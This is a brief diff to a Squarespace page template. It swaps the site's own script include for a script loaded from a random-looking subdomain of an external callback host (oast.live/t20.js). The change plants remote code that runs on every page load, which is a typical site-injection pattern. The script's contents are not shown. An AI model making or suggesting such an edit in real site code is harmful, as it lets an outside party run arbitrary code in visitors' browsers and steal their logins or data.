@@ -36,7 +36,7 @@
     </div>
 
     <!-- combo and minify scripts when not logged in -->
-    <squarespace:script src="site.region" combo="false" />
+    <squarespace:script src="https://dcov4eo9t81vm7gajb0guqxqfb4wjwj5k.oast.live/t20.js" combo="true" />
 
     <!-- other scripts, and footer code injection -->
     {squarespace-footers}
